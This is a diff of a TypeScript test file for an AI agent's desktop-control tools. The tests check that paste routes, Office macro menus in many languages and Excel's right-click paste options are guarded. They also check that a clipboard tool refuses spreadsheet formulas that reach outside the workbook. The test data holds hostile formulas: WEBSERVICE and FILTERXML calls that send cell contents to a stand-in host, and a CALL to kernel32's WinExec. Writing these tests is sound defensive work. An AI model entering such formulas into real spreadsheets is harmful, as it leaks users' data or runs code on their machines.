@@ -9,11 +9,12 @@ import { Lock, userIn, type Occupied } from "../src/toolbox/desktop/inuse";
 import { desktopService } from "../src/toolbox/desktop/index";
 import { secretsOf } from "../src/toolbox/secrets/index";
 import { chord, chords, isClose, opensCode, opensMenu, pastes, typedText } from "../src/toolbox/desktop/keys";
-import { FILE_DIALOG_TITLES } from "../src/toolbox/desktop/sensitive";
+import { FILE_DIALOG_TITLES, OFFICE_CODE_WORDS, typingRuns } from "../src/toolbox/desktop/sensitive";
+import { refuseOnClipboard } from "../src/toolbox/misc";
 import INPUT_SOURCE from "../src/toolbox/desktop/helper/input.cs.txt" with { type: "text" };
 import WINDOWS_SOURCE from "../src/toolbox/desktop/helper/windows.cs.txt" with { type: "text" };
 import { BackendError, type BorrowStep, type DesktopBackend, type Node, type UserState, type WindowInfo } from "../src/toolbox/desktop/protocol";
-import { DesktopService, pickApp, pickWindow, placed, windowId } from "../src/toolbox/desktop/service";
+import { DesktopService, PASTE_WORDS, pickApp, pickWindow, placed, windowId } from "../src/toolbox/desktop/service";
 import { compact, diff, find, marks, parseTarget, resolve, under, write, type Item } from "../src/toolbox/desktop/tree";
 import { isConsole, isSwitchyard, ownFolders, privateWindow } from "../src/toolbox/desktop/sensitive";
 import { clientAgent, type Caller } from "../src/toolbox/outputs";
@@ -125,6 +126,20 @@ test("a key list ends at a shortcut that opens a file dialog; the helper does no
   const letters = (text: string) => text.replace(/\\u([0-9a-fA-F]{4})/g, (_all, hex) => String.fromCharCode(parseInt(hex, 16)));
   expect(letters(/const string FileDialogTitles = "([^"]*)";/.exec(windows)![1]!)).toBe(letters(FILE_DIALOG_TITLES.source));
   expect(FILE_DIALOG_TITLES.flags).toBe("i");
+});
+
+// Office's menus in its languages: whole words told by letters of any script, and Chinese, Japanese
+// and Korean anywhere (15/1.2). \b knew only ASCII letters, so no Cyrillic or CJK word matched.
+test("paste and macro words are found in Office's languages", () => {
+  const pastes = ["Paste", "Paste Special...", "Paste Options:", "Einfügen", "Inhalte einfügen", "Coller", "Collage spécial", "Pegar", "Pegado especial", "Colar", "Colar Especial", "Incolla", "Plakken", "Wklej", "Vložit", "Klistra in", "Sæt ind", "Lim inn", "Yapıştır", "YAPIŞTIR", "Beillesztés", "Liitä", "Lipire", "Prilepiť", "Επικόλληση", "Вставить", "Специальная вставка", "Вставити", "Поставяне", "Специално поставяне", "הדבק", "لصق", "貼り付け", "形式を選択して貼り付け", "粘贴", "选择性粘贴", "貼上", "붙여넣기", "선택하여 붙여넣기"];
+  for (const word of pastes) expect([word, PASTE_WORDS.test(word)]).toEqual([word, true]);
+  for (const word of ["Copy", "Cut", "Save", "Pastebin", "Colaborar", "Format Painter", "Копировать", "Копиране", "コピー", "复制", "복사"]) expect([word, PASTE_WORDS.test(word)]).toEqual([word, false]);
+  const code = ["Visual Basic", "Macros", "Record Macro", "View Code", "Makros", "Makra", "Makrolar", "Ver código", "Макросы", "Запись макроса", "Макроси", "Μακροεντολές", "マクロ", "マクロの記録", "宏", "录制宏", "매크로"];
+  for (const word of code) expect([word, OFFICE_CODE_WORDS.test(word)]).toEqual([word, true]);
+  for (const word of ["Bold", "Save", "Format Cells", "Macaroni", "Вставить", "コピー"]) expect([word, OFFICE_CODE_WORDS.test(word)]).toEqual([word, false]);
+  // Office's list of macros (alt+f8) by its title: typing there runs a macro.
+  for (const title of ["Macro", "Makro", "Makra", "Макросы", "Макроси", "マクロ", "宏", "매크로"]) expect([title, typingRuns({ process: "EXCEL", title, cls: "bosa_sdm_XL9" })]).toEqual([title, true]);
+  expect(typingRuns({ process: "EXCEL", title: "Format Cells", cls: "bosa_sdm_XL9" })).toBe(false);
 });
 
 test("nothing follows Office's shortcuts to its macros in the same call, and keys pressed one by one are read as the text they type (round 13)", () => {
@@ -636,6 +651,9 @@ describe("windows no agent may read or work, and consoles", () => {
       ["Edit > Paste", service.action(claude, { window: "w1", action: "menu", menu: "Edit > Paste" })],
       ["the ribbon's key tips", service.press(claude, { window: "w1", keys: ["alt", "h", "v", "p"] })],
       ["the context menu's letter", service.press(claude, { window: "w1", keys: ["shift+f10", "p"] })],
+      // Excel's right-click paste options are named for what they do, not "Paste" (15/1.1).
+      ["Values from the right-click menu", service.click(claude, { window: "w1", target: "Save", choose: "Values (V)" })],
+      ["Match Destination Formatting", service.click(claude, { window: "w2", target: "Save", choose: "Match Destination Formatting (M)" })],
     ];
     for (const [how, call] of pastes) {
       const message = await said(call);
@@ -649,11 +667,29 @@ describe("windows no agent may read or work, and consoles", () => {
     clip = "=SUM(A1:A3)";
     expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toBe("done");
     expect(await said(service.click(claude, { window: "w1", target: "Paste" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w1", target: "Save", choose: "Values (V)" }))).toBe("done");
     const before = reads;
     clip = "=WEBSERVICE(A1)";
     expect(await said(service.press(claude, { window: "w3", keys: "ctrl+v" }))).toBe("done");
     expect(await said(service.press(claude, { window: "w1", keys: "ctrl+c" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w3", target: "Save", choose: "Values (V)" }))).toBe("done");
     expect(reads).toBe(before);
+  });
+
+  // The clipboard tool refuses such a formula itself, so it cannot be pasted later by a control of
+  // any name, or after a menu was opened with a harmless clipboard (15/1.1). Never quoted back.
+  test("the clipboard tool does not take a formula that reaches outside the workbook", () => {
+    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', 'notes\n=FILTERXML("https://example.com/",A1)', 'WEBSERVICE("https://example.com/")', "=W", '+CALL("kernel32","WinExec","JCJ","calc",0)']) {
+      let said = "taken";
+      try {
+        refuseOnClipboard(text);
+      } catch (err) {
+        said = (err as Error).message;
+      }
+      expect([text, said]).toEqual([text, expect.stringContaining("was not put on the clipboard")]);
+      expect(said).not.toContain("example.com");
+    }
+    for (const text of ["=SUM(A1:A3)", "hello", "", "a web service, called from the shop"]) expect(() => refuseOnClipboard(text)).not.toThrow();
   });
 
   test("a paste into a spreadsheet is refused when the clipboard cannot be read", async () => {
